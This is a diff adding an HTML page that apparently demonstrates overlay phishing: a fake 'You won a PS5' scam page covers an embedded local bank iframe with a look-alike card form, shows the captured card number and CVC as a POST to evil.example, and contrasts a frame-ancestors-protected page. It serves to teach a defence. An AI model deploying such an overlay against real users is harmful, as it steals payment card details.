@@ -1,0 +1,216 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>🎉 You Won! Claim Your Free Prize</title>
+  <style>
+    * { box-sizing: border-box; }
+    body {
+      margin: 0;
+      font-family: system-ui, -apple-system, "Segoe UI", Roboto, sans-serif;
+      background: #12141c;
+      color: #e7ebf0;
+      line-height: 1.5;
+    }
+    header {
+      background: linear-gradient(135deg, #7b2ff7, #f107a3);
+      padding: 22px 20px;
+      text-align: center;
+    }
+    header h1 { margin: 0; font-size: 22px; }
+    header p { margin: 4px 0 0; opacity: 0.9; font-size: 14px; }
+
+    .wrap { max-width: 900px; margin: 0 auto; padding: 20px; }
+    .lede { text-align: center; font-size: 15px; color: #c2c9d2; }
+
+    .stage {
+      display: grid;
+      grid-template-columns: 420px 1fr;
+      gap: 22px;
+      margin-top: 20px;
+      align-items: start;
+    }
+    @media (max-width: 820px) { .stage { grid-template-columns: 1fr; } }
+
+    /* The framed "payment" area. position:relative anchors the overlay. */
+    .frame-area {
+      position: relative;
+      width: 420px;
+      max-width: 100%;
+      background: #fff;
+      border-radius: 12px;
+      overflow: hidden;
+      box-shadow: 0 10px 40px rgba(0,0,0,.4);
+    }
+    iframe {
+      display: block;
+      width: 420px;
+      max-width: 100%;
+      height: 430px;
+      border: 0;
+    }
+
+    /* The malicious overlay: a fake card form the ATTACKER controls,
+       laid exactly over the real bank iframe. Toggled by JS. */
+    .overlay {
+      position: absolute;
+      inset: 0;
+      background: #fff;
+      padding: 20px;
+      display: none;
+      flex-direction: column;
+    }
+    .overlay.show { display: flex; }
+    .overlay .brand { color: #0b6e4f; font-weight: 700; font-size: 18px; }
+    .overlay .sub { color: #6b7a86; font-size: 13px; margin: 4px 0 14px; }
+    .overlay label { display:block; font-size: 12px; font-weight:600; color:#6b7a86;
+      text-transform: uppercase; letter-spacing:.04em; margin: 10px 0 5px; }
+    .overlay input { width:100%; padding:11px 12px; font-size:15px; border:1px solid #d7dee3; border-radius:8px; }
+    .overlay .row { display:flex; gap:10px; }
+    .overlay .row > div { flex:1; }
+    .overlay button { margin-top:16px; padding:12px; width:100%; font-weight:700; color:#fff;
+      background:#0b6e4f; border:none; border-radius:8px; cursor:pointer; }
+
+    .controls { margin-top: 18px; }
+    .controls .btns { display:flex; gap:10px; flex-wrap: wrap; }
+    .controls button {
+      padding: 9px 14px; border-radius: 8px; border: 1px solid #3a3f52;
+      background: #1c2030; color: #e7ebf0; cursor: pointer; font-size: 14px;
+    }
+    .controls button.active { background: #f107a3; border-color: #f107a3; }
+    .controls .src { margin-top: 12px; font-size: 13px; color:#9aa4b2; }
+    .controls .src a { color:#8ab4ff; }
+
+    .panel {
+      background: #0b0d14;
+      border: 1px solid #2a2f42;
+      border-radius: 12px;
+      padding: 16px;
+      font-family: ui-monospace, "SF Mono", Menlo, monospace;
+    }
+    .panel h3 { margin: 0 0 8px; font-size: 13px; color:#f107a3; letter-spacing:.05em; }
+    .panel .hint { color:#6b7a86; font-size: 12px; font-family: system-ui; }
+    #loot { font-size: 13px; white-space: pre-wrap; word-break: break-all; color:#7CFC98; min-height: 90px; }
+
+    .note {
+      margin-top: 26px; padding: 16px; border-left: 3px solid #f107a3;
+      background: #191b26; border-radius: 6px; font-size: 14px;
+    }
+    .note strong { color:#f107a3; }
+    code { background:#0b0d14; padding:1px 6px; border-radius:4px; font-size: 13px; }
+  </style>
+</head>
+<body>
+  <header>
+    <h1>🎉 Congratulations! You've won a PlayStation 5!</h1>
+    <p>Just pay $49.00 for shipping to claim your prize. Secured by SafeBank.</p>
+  </header>
+
+  <div class="wrap">
+    <p class="lede">To build trust, we embed <strong>SafeBank's real payment page</strong> below.
+      Look — it's genuinely <code>localhost:8000</code>, the actual bank. What could go wrong?</p>
+
+    <div class="stage">
+      <div class="frame-area">
+        <!-- The genuine bank payment page, embedded by the attacker -->
+        <iframe id="bankFrame" src="http://localhost:8000/pay.html" title="SafeBank payment"></iframe>
+
+        <!-- The attacker's fake, pixel-matched card form -->
+        <form class="overlay" id="overlay" autocomplete="off">
+          <div class="brand">🔒 SafeBank Pay</div>
+          <div class="sub">Enter your card details to complete the payment of <strong>$49.00</strong>.</div>
+          <label>Cardholder name</label>
+          <input name="name" placeholder="Jane Doe">
+          <label>Card number</label>
+          <input name="card" inputmode="numeric" placeholder="1234 5678 9012 3456">
+          <div class="row">
+            <div><label>Expiry</label><input name="exp" placeholder="MM/YY"></div>
+            <div><label>CVC</label><input name="cvc" inputmode="numeric" placeholder="123"></div>
+          </div>
+          <button type="submit">Pay $49.00</button>
+        </form>
+      </div>
+
+      <div>
+        <div class="controls">
+          <div class="btns">
+            <button id="btnOff" class="active">😴 Attack OFF (real iframe)</button>
+            <button id="btnOverlay">😈 Overlay phishing ON</button>
+          </div>
+          <div class="src">
+            iframe target:
+            <button id="btnVuln" class="active" style="padding:4px 8px;font-size:12px;">/pay.html (vulnerable)</button>
+            <button id="btnSecure" style="padding:4px 8px;font-size:12px;">/pay-secure.html (protected)</button>
+          </div>
+        </div>
+
+        <div class="panel" style="margin-top:16px;">
+          <h3>▶ ATTACKER'S SERVER — captured keystrokes</h3>
+          <div class="hint">Everything you type into the fake overlay is exfiltrated here in real time.</div>
+          <div id="loot">(nothing captured yet)</div>
+        </div>
+
+        <div class="note">
+          <strong>What's happening?</strong> With the overlay ON, you are NOT typing into the bank.
+          The attacker painted its own look-alike form on top of the real iframe. The Same-Origin
+          Policy stops the attacker from reading the <em>bank's</em> fields — so instead it simply
+          covers them with its own. Now flip the iframe target to
+          <code>/pay-secure.html</code>: the real page refuses to load in a frame at all
+          (<code>frame-ancestors 'none'</code>), which removes the trust bait the scam relied on.
+        </div>
+      </div>
+    </div>
+  </div>
+
+  <script>
+    const overlay = document.getElementById('overlay');
+    const loot = document.getElementById('loot');
+    const frame = document.getElementById('bankFrame');
+
+    const btnOff = document.getElementById('btnOff');
+    const btnOverlay = document.getElementById('btnOverlay');
+    const btnVuln = document.getElementById('btnVuln');
+    const btnSecure = document.getElementById('btnSecure');
+
+    const stolen = {};
+
+    function render() {
+      const parts = [];
+      for (const k of ['name', 'card', 'exp', 'cvc']) {
+        if (stolen[k]) parts.push(k.padEnd(5) + ': ' + stolen[k]);
+      }
+      loot.textContent = parts.length
+        ? 'POST https://evil.example/collect\n\n' + parts.join('\n')
+        : '(nothing captured yet)';
+    }
+
+    // The attack: capture every keystroke in the fake form.
+    overlay.addEventListener('input', (e) => {
+      stolen[e.target.name] = e.target.value;
+      render();
+    });
+    overlay.addEventListener('submit', (e) => {
+      e.preventDefault();
+      overlay.querySelector('button').textContent = '✓ Prize claimed!';
+    });
+
+    function setAttack(on) {
+      overlay.classList.toggle('show', on);
+      btnOverlay.classList.toggle('active', on);
+      btnOff.classList.toggle('active', !on);
+    }
+    btnOff.onclick = () => setAttack(false);
+    btnOverlay.onclick = () => setAttack(true);
+
+    function setSrc(secure) {
+      frame.src = secure ? 'http://localhost:8000/pay-secure.html'
+                         : 'http://localhost:8000/pay.html';
+      btnSecure.classList.toggle('active', secure);
+      btnVuln.classList.toggle('active', !secure);
+    }
+    btnVuln.onclick = () => setSrc(false);
+    btnSecure.onclick = () => setSrc(true);
+  </script>
+</body>
+</html>
